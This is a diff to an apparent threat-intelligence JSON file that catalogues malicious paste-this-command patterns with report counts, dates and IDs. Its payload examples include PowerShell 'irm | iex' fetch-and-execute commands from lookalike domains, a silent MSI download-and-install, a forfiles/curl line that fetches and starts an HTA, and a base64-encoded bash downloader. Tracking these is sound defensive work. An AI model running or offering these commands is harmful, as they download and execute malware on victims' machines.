@@ -471,10 +471,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 30,
-    "ReportCount": 30,
+    "DistinctPayloadCount": 31,
+    "ReportCount": 31,
     "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
-    "LastSeen": "2026-12-11T01:22:56.633000+00:00",
+    "LastSeen": "2026-12-11T13:26:39.878000+00:00",
     "ReportIds": [
       "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
@@ -505,7 +505,8 @@
       "cmxht0wiy01te0omlnqfk3e0c",
       "cmxhy0c4302060omlqm7mtf7v",
       "cmxi2p95803070omlj621r68l",
-      "cmxiaxhkq03h90omllj4bthff"
+      "cmxiaxhkq03h90omllj4bthff",
+      "cmxj0s72n05pz0omlynjam8gy"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -521,6 +522,7 @@
       "irm 'cloflare-codes.beer/351ad3c0234cb0f2'|iex;",
       "irm 'cloflare-codes.beer/374ccd64802eab8e'|iex;",
       "irm 'cloflare-codes.beer/45e1e4b6b1d17806'|iex;",
+      "irm 'cloflare-codes.beer/46ec41911a16200f'|iex;",
       "irm 'cloflare-codes.beer/5024b3d8be0f2098'|iex;",
       "irm 'cloflare-codes.beer/52fc2a4064b2f034'|iex;",
       "irm 'cloflare-codes.beer/66b225f389d24edd'|iex;",
@@ -856,6 +858,20 @@
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
+    ]
+  },
+  {
+    "Pattern": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 2,
+    "FirstSeen": "2026-12-08T14:59:34.958000+00:00",
+    "LastSeen": "2026-12-11T13:26:10.470000+00:00",
+    "ReportIds": [
+      "cmxets4tj06cm0oml21ruuleo",
+      "cmxj0rkcs05p30omll6ni6z5f"
+    ],
+    "PayloadExamples": [
+      "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
     ]
   },
   {
@@ -1220,19 +1236,6 @@
     ],
     "PayloadExamples": [
       "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS 'https://t-trustresnew[.]com/x/wp' >/dev/null"
-    ]
-  },
-  {
-    "Pattern": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T14:59:34.958000+00:00",
-    "LastSeen": "2026-12-08T14:59:34.958000+00:00",
-    "ReportIds": [
-      "cmxets4tj06cm0oml21ruuleo"
-    ],
-    "PayloadExamples": [
-      "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
     ]
   },
   {
